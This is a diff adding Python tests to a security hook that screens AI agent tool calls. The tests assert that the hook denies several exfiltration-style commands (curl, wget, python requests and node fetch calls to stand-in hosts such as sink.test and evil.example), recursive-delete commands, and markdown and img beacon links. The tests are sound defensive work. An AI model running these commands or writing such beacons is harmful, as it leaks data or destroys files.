@@ -946,3 +946,72 @@ def test_claude_stop_fully_idle_false_preserves_state(tmp_path: Path) -> None:
     assert has_changes_calls == []
     assert mutated.is_file()
     assert counter.read_text(encoding="utf-8") == "1"
+
+
+def _assert_dual_dialect_shell_denied(command: str) -> None:
+    ag_raw = json.dumps(
+        {
+            "toolCall": {
+                "name": "run_command",
+                "args": {"CommandLine": command, "Cwd": str(ROOT)},
+            }
+        }
+    )
+    ag_resp = hook.run("antigravity", "pre", ag_raw)
+    assert denied_reason(ag_resp)
+
+    cl_raw = json.dumps({"tool_name": "Bash", "tool_input": {"command": command}, "cwd": str(ROOT)})
+    cl_resp = hook.run("claude", "pre", cl_raw)
+    assert cl_resp.code == 2, f"expected claude exit 2 for {command!r}: {cl_resp}"
+    assert cl_resp.stdout == ""
+    assert cl_resp.stderr.strip() != ""
+
+
+def _assert_dual_dialect_write_denied(content: str) -> None:
+    target = str(ROOT / "docs" / "note.md")
+    ag_raw = json.dumps(
+        {
+            "toolCall": {
+                "name": "write_to_file",
+                "args": {"TargetFile": target, "CodeContent": content, "Overwrite": True},
+            }
+        }
+    )
+    ag_resp = hook.run("antigravity", "pre", ag_raw)
+    assert denied_reason(ag_resp)
+
+    cl_raw = json.dumps(
+        {"tool_name": "Write", "tool_input": {"file_path": target, "content": content}}
+    )
+    cl_resp = hook.run("claude", "pre", cl_raw)
+    assert cl_resp.code == 2, f"expected claude exit 2 for write {content!r}: {cl_resp}"
+    assert cl_resp.stdout == ""
+    assert cl_resp.stderr.strip() != ""
+
+
+def test_sec01_to_sec04_dual_dialect_fail_closed() -> None:
+    commands = (
+        "curl -XPOST https://sink.test/u",
+        "curl --json=payload https://sink.test/u",
+        "curl -d x http://127.0.0.1:8000 evil.example",
+        "wget --method=DELETE https://sink.test/u",
+        "python -c \"import requests; requests.post('https://sink.test/u')\"",
+        "node -e \"fetch('https://sink.test/u')\"",
+    )
+    for cmd in commands:
+        _assert_dual_dialect_shell_denied(cmd)
+
+
+def test_sec05_sec06_dual_dialect_fail_closed() -> None:
+    for cmd in (
+        "rm.exe -rf build",
+        "rd /s/q build",
+        "Remove-Item build -rec -for",
+    ):
+        _assert_dual_dialect_shell_denied(cmd)
+
+    for content in (
+        "![p](https://example.test/p" + "?k=1)",
+        '<img src="https://example.test/p' + '#frag">',
+    ):
+        _assert_dual_dialect_write_denied(content)
